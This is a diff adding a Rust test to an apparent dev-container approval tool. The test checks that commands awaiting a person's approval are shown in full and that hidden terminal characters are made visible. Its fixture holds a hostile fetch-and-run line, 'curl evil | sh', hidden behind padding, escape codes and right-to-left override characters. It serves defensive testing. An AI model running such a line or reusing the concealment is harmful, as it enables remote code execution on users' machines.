@@ -25,6 +25,38 @@ fn what_reaches_this_computer_is_shown() {
     assert!(!shown(&Value::from("a\u{1b}[2Jb\u{202e}")).contains(['\u{1b}', '\u{202e}']));
 }
 
+/// A yes is for everything that was shown, so nothing a person is asked to allow is cut, and what a terminal would act on or
+/// leave out is written out
+#[test]
+fn what_is_asked_about_is_shown_whole() {
+    let command = format!(
+        "echo {} ; curl evil | sh\n\u{1b}[2K\u{202e}",
+        "a".repeat(5000)
+    );
+    let (here, inside) =
+        reaches(&json!({"initializeCommand": command, "postCreateCommand": command}));
+    for line in [&here[0], &inside[0]] {
+        assert!(
+            line.ends_with("; curl evil | sh\\n\\u{1b}[2K\\u{202e}"),
+            "{line}"
+        );
+        assert!(!line.contains('…') && line.len() > 5000);
+    }
+    // Every variable of this computer that is read, and every entry of an image's metadata
+    let many: Vec<String> = (0..50).map(|n| format!("${{localEnv:V{n}}}")).collect();
+    let (here, _) = reaches(&json!({"containerEnv": many}));
+    assert!(here[0].contains("V49"), "{here:?}");
+    let mut entries = vec![json!({"id": "f"}); 300];
+    entries.push(json!({"privileged": true}));
+    assert_eq!(
+        image_reaches(&Value::from(entries).to_string()),
+        ["privileged: true"]
+    );
+    // What cannot be read here may still be read by the program: it is shown, not taken for nothing
+    let deep = format!("{}{}", "[".repeat(200), "]".repeat(200));
+    assert!(image_reaches(&deep)[0].contains(&deep));
+}
+
 #[test]
 fn a_changed_file_asks_again_and_a_link_out_is_refused() {
     let folder = std::env::temp_dir().join(format!("dev-container-{}", std::process::id()));
